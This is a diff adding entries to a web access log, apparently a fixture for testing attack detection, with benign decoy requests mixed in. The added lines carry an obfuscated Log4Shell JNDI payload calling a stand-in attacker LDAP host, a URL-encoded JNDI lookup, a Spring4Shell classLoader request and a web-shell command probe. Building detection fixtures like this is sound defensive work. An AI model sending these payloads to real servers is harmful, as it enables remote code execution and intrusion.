@@ -106,3 +106,8 @@
 192.0.2.11 - - [24/Nov/2026:02:42:45 +0800] "GET /menu HTTP/1.1" 200 1834 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"
 192.0.2.12 - - [24/Nov/2026:02:43:30 +0800] "GET /outlets HTTP/1.1" 200 1834 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"
 192.0.2.13 - - [24/Nov/2026:02:44:15 +0800] "GET /blog/union-select-guide HTTP/1.1" 200 1834 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"
+198.51.100.77 - - [24/Nov/2026:02:45:02 +0800] "GET / HTTP/1.1" 200 1834 "-" "${${lower:j}${::-n}di:${lower:l}dap://callback.attacker.example:1389/Basic/Command/Base64/aWQ=}"
+198.51.100.77 - - [24/Nov/2026:02:45:04 +0800] "GET /api/health?v=%24%7Bjndi%3Aldap%3A%2F%2Fcallback.attacker.example%2Fb%7D HTTP/1.1" 200 41 "-" "Mozilla/5.0"
+2001:db8::bad - - [24/Nov/2026:02:46:10 +0800] "GET /?class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7Bc2%7Di HTTP/1.1" 200 1834 "-" "python-requests/2.31.0"
+2001:db8::bad - - [24/Nov/2026:02:46:14 +0800] "GET /tomcatwar.jsp?pwd=j&cmd=whoami HTTP/1.1" 404 153 "-" "python-requests/2.31.0"
+192.0.2.14 - - [24/Nov/2026:02:47:00 +0800] "GET /blog/log4j-jndi-lookups-explained HTTP/1.1" 200 1834 "https://news.example/log4shell-${jndi}-recap" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36"
